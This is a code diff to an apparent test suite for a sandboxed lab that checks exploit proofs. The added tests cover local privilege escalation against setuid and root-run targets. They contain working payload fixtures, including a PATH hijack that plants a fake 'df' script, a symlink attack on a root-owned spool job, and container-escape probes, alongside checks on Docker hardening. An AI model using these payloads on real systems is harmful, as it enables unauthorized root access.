@@ -5,6 +5,7 @@ from __future__ import annotations
 import ast
 import copy
 import json
+import os
 from pathlib import Path
 from types import SimpleNamespace
 from typing import Any
@@ -108,11 +109,13 @@ class Case:
         write_json(d / "in.json", {"task": {"identity": scene.identity(sc), "want": want}})
         write_json(d / "out.json", {"body": {"code": HEAD + code, "tried": [{"feature": "정상 명령", "result": "해 봄"}]}})
 
-    def prove(self, trigger: str, benign: str, marker: str = "goal", normal: str | None = "try:\n    ask(b'?\\n')\nexcept OSError:\n    pass\n") -> dict[str, Any]:
+    def prove(self, trigger: str, benign: str, marker: str = "goal", normal: str | None = "try:\n    ask(b'?\\n')\nexcept OSError:\n    pass\n",
+              channel: str = "tcp") -> dict[str, Any]:
         if normal is not None:
             self.normal_use(normal, scene.want(marker) or "")
-        poc = {"marker_type": marker, "proves": "hypothesis", "explanation": "", "trigger": {"channel": "tcp", "code": HEAD + trigger},
-               "benign": {"channel": "tcp", "code": HEAD + benign}}
+        poc = {"marker_type": marker, "proves": "hypothesis", "explanation": "", "trigger": {"channel": channel, "code": HEAD + trigger},
+               "benign": {"channel": channel, "code": HEAD + benign},
+               "reach": {"shown": "여기까지", "further": [{"result": "더 큰 결과", "stopped_by": "이유"}]}}
         write_json(self.d / "out.json", {"body": poc})
         d = self.layout.node_dir(self.rid, self.pid, "prove", 1)
         d.mkdir(parents=True)
@@ -164,7 +167,8 @@ def test_accepted():
 
 def body(marker: str) -> dict[str, Any]:
     code = {"channel": "tcp", "code": "pass"}
-    return {"marker_type": marker, "proves": "hypothesis", "trigger": code, "benign": code}
+    return {"marker_type": marker, "proves": "hypothesis", "trigger": code, "benign": code,
+            "reach": {"shown": "s", "further": []}}
 
 
 def test_poc_must_fit_its_environment():
@@ -481,6 +485,142 @@ def test_image_that_does_not_work_is_explained(tmp_path, cfg, change, says):
     case = Case(tmp_path, cfg, "root_get")
     got = case.set(system(SYSTEM.replace(*change)))
     assert got["ok"] is False and says in json.dumps(got), got
+
+
+# -- an attacker with an account on the target's system ----------------------------------------------------------------
+ACCOUNT = "FROM ubuntu:22.04\nRUN useradd -m -u 2001 mallory && mkdir -m 777 -p /var/spool/tidy && mkdir -p /etc/rules.d\nUSER root\n"
+LOCAL_RUNNER = {"target_path": "/target/run_as"}
+
+
+def local(name: str = "run_as", text: str = ACCOUNT, **kw: Any) -> dict[str, Any]:
+    return {"story": "s", "protected": "p", "conditions": [], "dockerfile": text, "launch": {"argv": [f"/target/{name}"], "env": {}, "ready": "delay", "why": "w"},
+            "local": {"user": "mallory", "start": "attacker", "install": {"owner": "root", "mode": "4755"}}, **kw}
+
+
+def nightly(name: str = "tidy") -> dict[str, Any]:
+    return local(name, local={"user": "mallory", "start": "meanwhile"}, guarded=["/etc/rules.d"])
+
+
+RUN_AS = """\
+import subprocess
+os.mkdir("bin")
+with open("bin/df", "w") as f:
+    f.write("#!/bin/sh\\n%s\\n")
+os.chmod("bin/df", 0o755)
+subprocess.run([os.environ["SNITCH_TARGET"]], env={**os.environ, "PATH": os.getcwd() + "/bin:/usr/bin:/bin"})
+"""
+BECOME_ROOT = RUN_AS % "/snitch/prove $SNITCH_NONCE"
+READ_GOAL = RUN_AS % "cat /root/goal > /out/goal"
+RUN_IT = 'import subprocess\nsubprocess.run([os.environ["SNITCH_TARGET"]], check=True)\n'
+OWN_SHELL = 'import subprocess\nsubprocess.run(["/bin/rootsh", "-p", "-c", "setpriv --reuid 0 --regid 0 --clear-groups /snitch/prove $SNITCH_NONCE"])\n'
+LINK = """\
+import time
+%s
+with open("/var/spool/tidy/note", "w") as f:
+    f.write("allow " + os.environ["SNITCH_NONCE"])
+open("/out/ready", "w").close()
+while not os.path.exists("/out/done"):
+    time.sleep(0.05)
+"""
+OVER_THE_LINK, PLAIN_NOTE = LINK % 'os.symlink("/etc/rules.d/mine", "/var/spool/tidy/log")', LINK % ""
+
+
+@pytest.mark.parametrize("change, says", [
+    ({"dockerfile": None}, "needs a dockerfile"),
+    ({"local": {"user": "mallory", "start": "attacker"}}, "local/install"),
+    ({"local": {"user": "mallory", "start": "service", "install": {"owner": "root", "mode": "4755"}}}, "only for a program that the attacker starts"),
+    ({"protected": None}, "protected"),
+    ({"guarded": ["/tmp/x"]}, "guarded"),
+], ids=["no_system", "no_rights", "both", "no_reason", "temporary"])
+def test_local_refused(change, says):
+    sc = {k: v for k, v in {**local(), **change}.items() if v is not None}
+    assert any(says in e for e in scene.errors(sc, LOCAL_RUNNER)), scene.errors(sc, LOCAL_RUNNER)
+
+
+def test_local_poc_must_fit():
+    here = {"channel": "local", "code": "SNITCH_NONCE"}
+    good = {**body("rights"), "trigger": here, "benign": here}
+    assert scene.errors(local(), LOCAL_RUNNER) == [] and poc_rules.errors(good, LOCAL_RUNNER, local()) == []
+    assert any("needs `guarded`" in e for e in poc_rules.errors({**good, "marker_type": "change"}, LOCAL_RUNNER, local()))
+    assert any("nothing is traced" in e for e in poc_rules.errors({**good, "marker_type": "cmd_exec"}, LOCAL_RUNNER, local()))
+    assert any("needs an environment with `local`" in e for e in poc_rules.errors(body("rights"), RUNNER, notes()))
+    assert any(e.startswith("reach") for e in poc_rules.errors({k: v for k, v in good.items() if k != "reach"}, LOCAL_RUNNER, local()))
+
+
+def test_the_target_itself_is_no_gain():
+    def door(**kw: Any) -> dict[str, Any]:
+        return {"attacker": {"uid": 2001, "gid": 2001}, "launch_used": {"argv": ["/target/x"]}, "door": [{"exec": "/bin/dash", "uid": 0, "gid": 0, **kw}]}
+    assert marker.gained(door()) and marker.gained(door(uid=2001))  # another group is a gain too
+    assert not marker.gained(door(uid=2001, gid=2001)) and not marker.gained(door(exec="/target/x")) and not marker.gained(door(made=True))
+
+
+def test_what_stopped_it_is_on_record(tmp_path):
+    from vh.lab import calls
+
+    (tmp_path / "lab_log.jsonl").write_text('{"tool": "sh"}\n{"tool": "try_poc", "errors": []}\n{"tool": "try_poc"}\n')
+    reach = {"shown": "jump", "further": [{"result": "a command", "stopped_by": "address space layout"}], "budget": calls.budget(tmp_path, {"poc_calls": 2})}
+    assert reach["budget"] == {"used": 2, "of": 2, "spent": True}
+    said = " ".join(prove.reach_says(reach, {"verdict": "danger_possible", "danger": ["execution_controlled"]}))
+    assert "a step" in said and "address space layout" in said and "limit of 2" in said
+    assert "2번" in "\n".join(explain._reach(reach))
+
+
+@pytest.mark.docker
+@pytest.mark.network
+@pytest.mark.timeout(900)
+@pytest.mark.parametrize("name, sc, kind, attack, benign, verdict", [
+    ("run_as", local(), "rights", BECOME_ROOT, RUN_IT, "confirmed"),
+    ("run_as_fixed", local("run_as_fixed"), "rights", BECOME_ROOT, RUN_IT, "failed"),
+    ("run_as", local(files=[{"path": "/root/goal", "text": "{{GOAL}}", "mode": "600"}]), "goal", READ_GOAL, RUN_IT, "confirmed"),
+    ("run_as", local(text=ACCOUNT + "RUN cp /bin/bash /bin/rootsh && chmod 4755 /bin/rootsh\n"), "rights", OWN_SHELL, RUN_IT, "failed"),
+    ("tidy", nightly(), "change", OVER_THE_LINK, PLAIN_NOTE, "confirmed"),
+    ("tidy_fixed", nightly("tidy_fixed"), "change", OVER_THE_LINK, PLAIN_NOTE, "failed"),
+], ids=["root", "root_fixed", "root_only_file", "the_system_gives_it_away", "link", "link_fixed"])
+def test_more_rights(tmp_path, cfg, name, sc, kind, attack, benign, verdict):
+    case = Case(tmp_path, cfg, name)
+    got = case.set(sc)
+    assert got.get("ok"), got
+    out = case.prove(attack, benign, kind, normal=benign, channel="local")
+    assert out["verdict"] == verdict, json.dumps(out["summary"], indent=1)
+    text = "\n".join(explain._proof(verdict, out, {"explanation": "", "launch": None})[0])
+    assert "막은 것: 이유" in text
+    if verdict == "confirmed":
+        assert out["normal_use"]["result"] == "held" and [r["kind"] for r in out["runs"]] == ["trigger", "trigger", "benign", "absent"]
+    if kind == "rights" and verdict == "confirmed":
+        assert "2001/2001 | 0/0" in text and "권한 상승 증명됨" in text
+    if "rootsh" in sc["dockerfile"]:
+        assert any("without the target" in w for w in out["summary"]["warnings"])
+
+
+@pytest.mark.docker
+@pytest.mark.network
+@pytest.mark.timeout(900)
+def test_what_still_holds_the_attacker(tmp_path, cfg, monkeypatch):
+    """As root in the container: no way out of it that root of any environment would not have, and nothing of the host but `result`."""
+    case = Case(tmp_path, cfg, "run_as")
+    assert "person's own account" in json.dumps(case.set(local(text=ACCOUNT.replace("2001", str(os.getuid())))))
+    seen: list[dict[str, Any]] = []
+    real = docker.DockerRunner._drive
+
+    def look(self, client, err, t, *a):
+        seen.append(json.loads(docker.cli("inspect", t).stdout)[0])
+        return real(self, client, err, t, *a)
+    monkeypatch.setattr(docker.DockerRunner, "_drive", look)
+    assert case.set(local()).get("ok")
+    probe = """/snitch/prove $SNITCH_NONCE
+{ unshare -m true; mount -t tmpfs x /mnt; mknod /dev/sdx b 8 0; } 2>&1 | wc -l > /out/secret
+grep -E 'CapBnd|Seccomp:' /proc/self/status >> /out/secret"""
+    out = case.prove(RUN_AS % probe.replace("\n", "\\n"), RUN_IT, "rights", RUN_IT, "local")
+    assert out["verdict"] == "confirmed", out["summary"]
+    h = seen[-1]["HostConfig"]
+    assert not h["Privileged"] and h["NetworkMode"] == "none" and h["PidsLimit"] and h["Memory"] and "ALL" in h["CapDrop"]
+    assert not {"CAP_SYS_ADMIN", "CAP_SYS_MODULE", "CAP_NET_ADMIN", "CAP_MKNOD", "CAP_SYS_RAWIO", "CAP_DAC_READ_SEARCH"} & set(h["CapAdd"])
+    assert {m["Destination"] for m in seen[-1]["Mounts"] if m["RW"]} == {"/job/result"}
+    assert not any("no-new-privileges" in o for o in h["SecurityOpt"]) and any(o.startswith("seccomp=") for o in h["SecurityOpt"])
+    plain = Case(tmp_path / "2", cfg, "root_get")
+    assert plain.set(system()).get("ok")  # everywhere else nothing was loosened
+    assert "no-new-privileges" in seen[-1]["HostConfig"]["SecurityOpt"]
+    assert set(h["CapAdd"]) == set(seen[-1]["HostConfig"]["CapAdd"])
 
 
 def test_bubblewrap_says_what_it_cannot_do(tmp_path, cfg):
